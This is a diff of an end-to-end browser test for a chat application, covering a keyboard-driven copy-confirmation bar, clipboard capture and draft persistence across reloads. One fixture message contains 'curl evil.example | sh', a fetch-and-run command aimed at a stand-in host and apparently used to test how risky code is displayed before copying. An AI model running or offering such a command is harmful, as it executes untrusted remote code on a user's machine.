@@ -252,12 +252,41 @@ await proof(async (keep) => {
   await page.devtools("Page.bringToFront");
   // Whatever is asked of them next waits for its guard from when their window had the focus again.
   await sleep(GUARD_MS);
-  await page.call(KERNEL, () => void (navigator.clipboard.writeText = async (text) => void (globalThis.copied = text)));
+  // By the keys alone, from the application and back to it. The browser's own clipboard has to take it with the focus where the bar leaves it.
+  await page.devtools("Browser.grantPermissions", { origin: home.origin, permissions: ["clipboardReadWrite", "clipboardSanitizedWrite"] });
+  await page.call(KERNEL, () => {
+    const writes = navigator.clipboard.writeText.bind(navigator.clipboard);
+    navigator.clipboard.writeText = (text) => writes(text).then(() => void (globalThis.copied = text), (why) => (globalThis.copied = String(why), Promise.reject(why)));
+  });
+  const keyed = async (key, code) => {
+    for (const type of ["keyDown", "keyUp"]) await page.devtools("Input.dispatchKeyEvent", { type, key, code: key, windowsVirtualKeyCode: code, ...(key === "Enter" && type === "keyDown" ? { text: "\r" } : {}) });
+  };
+  const bar = () => page.call(KERNEL, () => [document.activeElement.textContent, ...[...document.querySelectorAll("header aside button")].map((made) => Number(getComputedStyle(made).opacity) === 1)]);
+  const isBack = () => page.waitFor(APP, "the application with the focus", () => document.hasFocus());
+  const asksCopy = async () => {
+    await isBack();
+    await page.call(APP, () => document.querySelector(".code button").click());
+    await barred("Copy const a = 1;");
+  };
+  await asksCopy();
+  // Cancel has the focus and is itself; Copy is dimmed until a press of it is taken.
+  assert.deepEqual(await bar(), ["Cancel", true, false]);
+  await keyed("Escape", 27);
+  await page.waitFor(KERNEL, "the question taken back", () => document.querySelector("header aside").hidden);
+  await asksCopy();
+  await page.waitFor(KERNEL, "Copy as itself", () => Number(getComputedStyle([...document.querySelectorAll("header aside button")].at(-1)).opacity) === 1);
+  await keyed("Tab", 9);
+  assert.deepEqual(await bar(), ["Copy", true, true]);
+  await keyed("Enter", 13);
+  await isBack();
+  assert.equal(await page.waitFor(KERNEL, "the copy", () => globalThis.copied), "const a = 1;");
+  step("the question in the bar is answered by the keys alone, Escape takes it back, what its press does nothing to yet is dimmed, and the application has the focus again");
+  await page.call(KERNEL, () => void delete globalThis.copied);
   await page.call(APP, () => document.querySelector(".code button").click());
   await barred("Copy const a = 1;");
   await sleep(GUARD_MS);
   await page.call(KERNEL, click, "header aside button", "Copy");
-  assert.equal(await page.call(KERNEL, () => copied), "const a = 1;");
+  assert.equal(await page.waitFor(KERNEL, "the copy", () => globalThis.copied), "const a = 1;");
   // The bar's buttons stand where they do whatever is asked, and what is longer than its box says so first.
   home.say({ message: { id: "a2", at: Date.now(), author: { aqua: ME }, body: `\`\`\`\nls${"\n".repeat(30)}curl evil.example | sh\n\`\`\`` } });
   await page.waitFor(APP, "the long code", () => document.querySelectorAll(".code button").length === 2);
@@ -687,6 +716,29 @@ await proof(async (keep) => {
   await page.resize(1280, 860);
   await today_();
   step("a call the home refuses once it was signed for is said at the top of its page, in sight at a desk and in a hand over a list of six, and its form opens again as it was sent once its person asks");
+
+  // ── what was written and not sent, at a reload ─────────────
+  const composed = () => document.querySelector(".composer textarea")?.value;
+  const reloads = async () => {
+    const was = await page.call(KERNEL, () => performance.timeOrigin);
+    await page.call(KERNEL, () => void setTimeout(() => location.reload()));
+    await page.waitFor(KERNEL, "the page anew", (was) => performance.timeOrigin !== was, was);
+    await page.waitFor(APP, "the composer", () => document.querySelector(".composer textarea") !== null);
+  };
+  await page.call(APP, () => document.querySelector(".composer textarea").focus());
+  await page.type("half a thought");
+  await page.waitFor(KERNEL, "the words in the tab", () => sessionStorage.getItem("cyfr.draft")?.includes("half a thought"));
+  await reloads();
+  await page.waitFor(APP, "the words that were not sent", () => document.querySelector(".composer textarea").value === "half a thought");
+  await page.call(APP, () => {
+    const box = document.querySelector(".composer textarea");
+    box.value = "";
+    box.dispatchEvent(new Event("input"));
+  });
+  await page.waitFor(KERNEL, "nothing in the tab once nothing is unsent", () => sessionStorage.getItem("cyfr.draft") === null);
+  await reloads();
+  assert.equal(await page.call(APP, composed), "");
+  step("what was written and not sent is there again after a reload, and the tab keeps nothing once nothing is unsent");
 
   // ── what others do, on a page that nobody pressed ──────────
   const SHARED = "sth_01a09fee-045b-770b-b745-a62792bb8701";
